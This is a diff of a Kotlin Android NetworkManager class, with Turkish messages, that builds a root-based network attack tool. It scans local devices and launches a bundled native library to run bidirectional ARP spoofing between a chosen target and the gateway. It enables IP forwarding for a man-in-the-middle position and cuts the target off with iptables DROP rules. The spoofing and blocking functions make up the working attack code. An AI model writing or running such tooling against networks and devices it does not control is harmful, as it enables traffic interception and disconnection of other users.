@@ -4,69 +4,110 @@ import android.content.Context
 import java.io.BufferedReader
 import java.io.File
 import java.io.InputStreamReader
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+
+data class NetworkDevice(
+    val ip: String,
+    val mac: String,
+    val state: String = "",
+    val isSelf: Boolean = false,
+    val isGateway: Boolean = false
+)
 
 class NetworkManager {
 
-    private var activeSpoofProcesses = mutableMapOf<String, Process>()
+    private val activeSpoofProcesses = mutableMapOf<String, MutableList<Process>>()
+    private val _logs = mutableListOf<String>()
+    private val timeFormat = SimpleDateFormat("HH:mm:ss", Locale.getDefault())
+
+    val logs: List<String>
+        get() = synchronized(_logs) { _logs.toList() }
+
+    private fun addLog(message: String) {
+        val entry = "[${timeFormat.format(Date())}] $message"
+        synchronized(_logs) {
+            _logs.add(0, entry)
+            if (_logs.size > 100) {
+                _logs.removeAt(_logs.lastIndex)
+            }
+        }
+    }
+
+    fun clearLogs() {
+        synchronized(_logs) { _logs.clear() }
+    }
+
+    private fun isValidIp(ip: String): Boolean {
+        val ipv4Regex = Regex("^((25[0-5]|2[0-4]\\d|[01]?\\d\\d?)\\.){3}(25[0-5]|2[0-4]\\d|[01]?\\d\\d?)$")
+        return ipv4Regex.matches(ip)
+    }
+
+    private fun isValidInterface(iface: String): Boolean {
+        return Regex("^[a-zA-Z0-9_.-]{1,15}$").matches(iface)
+    }
 
     private fun runRootCommand(command: String): Pair<Boolean, String> {
         return try {
             val process = Runtime.getRuntime().exec(arrayOf("su", "-c", command))
-            val output = StringBuilder()
+            val stdout = StringBuilder()
+            val stderr = StringBuilder()
+
             BufferedReader(InputStreamReader(process.inputStream)).use { reader ->
                 var line: String?
                 while (reader.readLine().also { line = it } != null) {
-                    output.append(line).append("\n")
+                    stdout.append(line).append("\n")
                 }
             }
+            BufferedReader(InputStreamReader(process.errorStream)).use { reader ->
+                var line: String?
+                while (reader.readLine().also { line = it } != null) {
+                    stderr.append(line).append("\n")
+                }
+            }
+
             val exitCode = process.waitFor()
-            Pair(exitCode == 0, output.toString().trim())
-        } catch (e: Exception) {
-            Pair(false, e.message ?: "Bilinmeyen hata")
-        }
-    }
-
-    fun getConnectedDevices(
-        interfaceName: String = "wlan0",
-        hideIpv6: Boolean = true
-    ): List<Pair<String, String>> {
-        val devices = mutableListOf<Pair<String, String>>()
-        // Önce tüm arayüzleri (Wi-Fi + Hotspot) tara
-        val (success, output) = runRootCommand("ip neigh show")
-        if (!success || output.isBlank()) return devices
-
-        for (line in output.lines()) {
-            val parts = line.trim().split("\\s+".toRegex())
-            if (parts.size < 4) continue
-
-            val ip = parts[0]
-            if (hideIpv6 && ip.contains(":")) continue
-
-            val lladdrIndex = parts.indexOf("lladdr")
-            if (lladdrIndex != -1 && lladdrIndex + 1 < parts.size) {
-                val mac = parts[lladdrIndex + 1]
-                val pair = Pair(ip, mac)
-                if (!devices.contains(pair)) {
-                    devices.add(pair)
-                }
+            val outText = stdout.toString().trim()
+            val errText = stderr.toString().trim()
+            val combined = when {
+                outText.isNotEmpty() && errText.isNotEmpty() -> "$outText\n$errText"
+                outText.isNotEmpty() -> outText
+                else -> errText
             }
+            if (exitCode != 0 && errText.isNotEmpty()) {
+                addLog("ERR ($command): $errText")
+            }
+            Pair(exitCode == 0, combined)
+        } catch (e: Exception) {
+            val msg = e.message ?: "Bilinmeyen hata"
+            addLog("EXC ($command): $msg")
+            Pair(false, msg)
         }
-        return devices
     }
 
-    fun blockDevice(ip: String): Boolean {
-        val cmd = "iptables -I FORWARD -s $ip -j DROP && iptables -I FORWARD -d $ip -j DROP"
-        return runRootCommand(cmd).first
+    fun checkRoot(): Boolean {
+        val (ok, out) = runRootCommand("id")
+        val isRoot = ok && out.contains("uid=0")
+        addLog("Root kontrolü: ${if (isRoot) "OK ($out)" else "Başarısız ($out)"}")
+        return isRoot
     }
 
-    fun unblockDevice(ip: String): Boolean {
-        val cmd = "iptables -D FORWARD -s $ip -j DROP && iptables -D FORWARD -d $ip -j DROP"
-        return runRootCommand(cmd).first
+    fun getLocalIpAddress(interfaceName: String = "wlan0"): String? {
+        if (!isValidInterface(interfaceName)) return null
+        val (ok, out) = runRootCommand("ip -4 addr show dev $interfaceName")
+        if (!ok || out.isBlank()) return null
+        val match = Regex("inet\\s+(\\d+\\.\\d+\\.\\d+\\.\\d+)/").find(out)
+        return match?.groupValues?.get(1)
     }
 
     fun findGatewayIpAddress(interfaceName: String = "wlan0"): String? {
-        // Önce belirtilen arayüzde dene, bulamazsa tüm route tablosunda ara
-        val queries = listOf("ip route show dev $interfaceName", "ip route show")
+        val queries = mutableListOf<String>()
+        if (isValidInterface(interfaceName)) {
+            queries.add("ip route show dev $interfaceName")
+        }
+        queries.add("ip route show")
+
         for (q in queries) {
             val (success, output) = runRootCommand(q)
             if (!success || output.isBlank()) continue
@@ -74,7 +115,7 @@ class NetworkManager {
                 val trimmed = line.trim()
                 if (trimmed.startsWith("default via ")) {
                     val parts = trimmed.split("\\s+".toRegex())
-                    if (parts.size >= 3) {
+                    if (parts.size >= 3 && isValidIp(parts[2])) {
                         return parts[2]
                     }
                 }
@@ -83,12 +124,100 @@ class NetworkManager {
         return null
     }
 
+    fun getMacForIp(ip: String, interfaceName: String = "wlan0"): String? {
+        if (!isValidIp(ip)) return null
+        val devClause = if (isValidInterface(interfaceName)) "dev $interfaceName" else ""
+        val (ok, output) = runRootCommand("ip neigh show $ip $devClause".trim())
+        if (ok && output.isNotBlank()) {
+            val parts = output.trim().split("\\s+".toRegex())
+            val lladdrIdx = parts.indexOf("lladdr")
+            if (lladdrIdx != -1 && lladdrIdx + 1 < parts.size) {
+                return parts[lladdrIdx + 1].lowercase(Locale.ROOT)
+            }
+        }
+        // Fallback: ping atıp tekrar dene
+        runRootCommand("ping -c 1 -W 1 $ip > /dev/null 2>&1")
+        val (ok2, output2) = runRootCommand("ip neigh show $ip")
+        if (ok2 && output2.isNotBlank()) {
+            val parts = output2.trim().split("\\s+".toRegex())
+            val lladdrIdx = parts.indexOf("lladdr")
+            if (lladdrIdx != -1 && lladdrIdx + 1 < parts.size) {
+                return parts[lladdrIdx + 1].lowercase(Locale.ROOT)
+            }
+        }
+        return null
+    }
+
+    fun getConnectedDevices(
+        interfaceName: String = "wlan0",
+        hideIpv6: Boolean = true
+    ): List<NetworkDevice> {
+        val localIp = getLocalIpAddress(interfaceName)
+        val gatewayIp = findGatewayIpAddress(interfaceName)
+
+        // Hafif ARP/neigh tazeleme (sadece interface geçerliyse)
+        val cmd = if (isValidInterface(interfaceName)) {
+            "ip neigh show dev $interfaceName"
+        } else {
+            "ip neigh show"
+        }
+
+        val (success, output) = runRootCommand(cmd)
+        val finalOutput = if (success && output.isNotBlank()) {
+            output
+        } else {
+            val (_, fallback) = runRootCommand("ip neigh show")
+            fallback
+        }
+
+        if (finalOutput.isBlank()) return emptyList()
+
+        val devices = mutableListOf<NetworkDevice>()
+        val seenIps = mutableSetOf<String>()
+
+        for (line in finalOutput.lines()) {
+            val parts = line.trim().split("\\s+".toRegex())
+            if (parts.size < 4) continue
+
+            val ip = parts[0]
+            if (hideIpv6 && ip.contains(":")) continue
+            if (seenIps.contains(ip)) continue
+
+            val state = parts.lastOrNull()?.uppercase(Locale.ROOT) ?: ""
+            if (state == "FAILED" || state == "INCOMPLETE") continue
+
+            val lladdrIndex = parts.indexOf("lladdr")
+            if (lladdrIndex != -1 && lladdrIndex + 1 < parts.size) {
+                val mac = parts[lladdrIndex + 1].lowercase(Locale.ROOT)
+                seenIps.add(ip)
+                devices.add(
+                    NetworkDevice(
+                        ip = ip,
+                        mac = mac,
+                        state = state,
+                        isSelf = (ip == localIp),
+                        isGateway = (ip == gatewayIp)
+                    )
+                )
+            }
+        }
+        addLog("Tarama tamamlandı ($interfaceName): ${devices.size} cihaz.")
+        return devices
+    }
+
     fun enableIpForwarding(): Boolean {
-        return runRootCommand("echo 1 > /proc/sys/net/ipv4/ip_forward").first
+        val (ok, _) = runRootCommand("echo 1 > /proc/sys/net/ipv4/ip_forward")
+        return ok
     }
 
     fun disableIpForwarding(): Boolean {
-        return runRootCommand("echo 0 > /proc/sys/net/ipv4/ip_forward").first
+        val (ok, _) = runRootCommand("echo 0 > /proc/sys/net/ipv4/ip_forward")
+        return ok
+    }
+
+    fun isMitmActive(targetIp: String): Boolean {
+        val procs = activeSpoofProcesses[targetIp] ?: return false
+        return procs.any { it.isAlive }
     }
 
     fun startArpSpoof(
@@ -96,39 +225,141 @@ class NetworkManager {
         targetIp: String,
         interfaceName: String = "wlan0"
     ): Pair<Boolean, String> {
+        if (!isValidInterface(interfaceName)) {
+            return Pair(false, "Geçersiz ağ arayüzü: $interfaceName")
+        }
+        if (!isValidIp(targetIp)) {
+            return Pair(false, "Geçersiz hedef IP: $targetIp")
+        }
+
+        val localIp = getLocalIpAddress(interfaceName)
+        if (targetIp == localIp) {
+            return Pair(false, "Kendi cihazına ARP/MITM uygulanamaz.")
+        }
+
         val gatewayIp = findGatewayIpAddress(interfaceName)
             ?: return Pair(false, "Gateway (modem) IP adresi bulunamadı.")
 
+        if (targetIp == gatewayIp) {
+            return Pair(false, "Modem (Gateway) doğrudan hedef seçilemez.")
+        }
+
+        val targetMac = getMacForIp(targetIp, interfaceName)
+            ?: return Pair(false, "Hedef MAC adresi bulunamadı: $targetIp")
+
+        val gatewayMac = getMacForIp(gatewayIp, interfaceName)
+            ?: return Pair(false, "Modem MAC adresi bulunamadı: $gatewayIp")
+
         val nativeLibPath = "${context.applicationInfo.nativeLibraryDir}/libarpspoof.so"
         if (!File(nativeLibPath).exists()) {
-            return Pair(false, "Dahili motor bulunamadı: $nativeLibPath")
+            val msg = "Dahili motor bulunamadı: $nativeLibPath"
+            addLog("ERR: $msg")
+            return Pair(false, msg)
         }
+
+        // Önce varsa eski süreci temizle
+        stopArpSpoof(targetIp)
 
         return try {
             enableIpForwarding()
-            val cmd = "$nativeLibPath $interfaceName $targetIp $gatewayIp"
-            val proc = Runtime.getRuntime().exec(arrayOf("su", "-c", cmd))
-            activeSpoofProcesses[targetIp] = proc
-            Pair(true, "ARP spoofing başlatıldı ($targetIp ↔ $gatewayIp)")
+            val cmdToTarget = "$nativeLibPath $interfaceName $targetIp $targetMac $gatewayIp $gatewayMac"
+            val cmdToGateway = "$nativeLibPath $interfaceName $gatewayIp $gatewayMac $targetIp $targetMac"
+
+            val proc1 = Runtime.getRuntime().exec(arrayOf("su", "-c", cmdToTarget))
+            val proc2 = Runtime.getRuntime().exec(arrayOf("su", "-c", cmdToGateway))
+
+            // İlk 400ms içinde çökme/hata var mı kontrol et
+            Thread.sleep(400)
+            if (!proc1.isAlive || !proc2.isAlive) {
+                val err1 = readStreamSafe(proc1.errorStream)
+                val err2 = readStreamSafe(proc2.errorStream)
+                proc1.destroy()
+                proc2.destroy()
+                val errMsg = listOf(err1, err2).filter { it.isNotBlank() }.joinToString(" | ")
+                    .ifBlank { "Süreç beklenmedik şekilde sonlandı (Root/SELinux kontrol edin)." }
+                addLog("ARP başlatma hatası ($targetIp): $errMsg")
+                return Pair(false, errMsg)
+            }
+
+            activeSpoofProcesses[targetIp] = mutableListOf(proc1, proc2)
+            val okMsg = "Çift yönlü ARP aktif: $targetIp ↔ $gatewayIp"
+            addLog(okMsg)
+            Pair(true, okMsg)
         } catch (e: Exception) {
-            Pair(false, "Başlatılamadı: ${e.message}")
+            val msg = "Başlatılamadı: ${e.message}"
+            addLog("EXC: $msg")
+            Pair(false, msg)
+        }
+    }
+
+    private fun readStreamSafe(stream: java.io.InputStream): String {
+        return try {
+            if (stream.available() > 0) {
+                stream.bufferedReader().readText().trim()
+            } else {
+                ""
+            }
+        } catch (_: Exception) {
+            ""
         }
     }
 
     fun stopArpSpoof(targetIp: String? = null): Boolean {
         return try {
             if (targetIp != null) {
-                activeSpoofProcesses.remove(targetIp)?.destroy()
-                runRootCommand("pkill -f \"libarpspoof.so.*$targetIp\"")
+                activeSpoofProcesses.remove(targetIp)?.forEach { it.destroy() }
+                if (isValidIp(targetIp)) {
+                    val escapedIp = targetIp.replace(".", "\\.")
+                    // Sadece tam IP eşleşmesini durdur (örn. 1.1 ile 1.10 karışmasın)
+                    runRootCommand("pkill -TERM -f \"libarpspoof\\.so.*(^|[[:space:]])$escapedIp([[:space:]]|$)\"")
+                }
+                addLog("ARP durduruldu: $targetIp (re-ARP tetiklendi)")
+                if (activeSpoofProcesses.isEmpty()) {
+                    disableIpForwarding()
+                }
             } else {
-                activeSpoofProcesses.values.forEach { it.destroy() }
+                activeSpoofProcesses.values.flatten().forEach { it.destroy() }
                 activeSpoofProcesses.clear()
-                runRootCommand("pkill -f libarpspoof.so")
+                runRootCommand("pkill -TERM -f libarpspoof\\.so")
                 disableIpForwarding()
+                addLog("Tüm ARP oturumları durduruldu.")
             }
             true
         } catch (e: Exception) {
+            addLog("stopArpSpoof hatası: ${e.message}")
             false
         }
+    }
+
+    fun blockDevice(
+        context: Context,
+        ip: String,
+        interfaceName: String = "wlan0"
+    ): Pair<Boolean, String> {
+        if (!isValidIp(ip)) return Pair(false, "Geçersiz IP: $ip")
+
+        // Normal Wi-Fi ağında trafiğin telefondan geçmesi için ARP/MITM aktif olmalı
+        if (!isMitmActive(ip)) {
+            val (ok, msg) = startArpSpoof(context, ip, interfaceName)
+            if (!ok) {
+                return Pair(false, "Engelleme için ARP başlatılamadı: $msg")
+            }
+        }
+
+        val cmd = "iptables -I FORWARD -s $ip -j DROP && iptables -I FORWARD -d $ip -j DROP"
+        val (ok, out) = runRootCommand(cmd)
+        if (ok) {
+            addLog("Cihaz kesildi (DROP + ARP): $ip")
+            return Pair(true, "Cihaz kesildi: $ip")
+        }
+        return Pair(false, "iptables hatası: $out")
+    }
+
+    fun unblockDevice(ip: String): Boolean {
+        if (!isValidIp(ip)) return false
+        val cmd = "iptables -D FORWARD -s $ip -j DROP; iptables -D FORWARD -d $ip -j DROP"
+        val (ok, _) = runRootCommand(cmd)
+        addLog("Engel kaldırıldı: $ip")
+        return ok
     }
 }
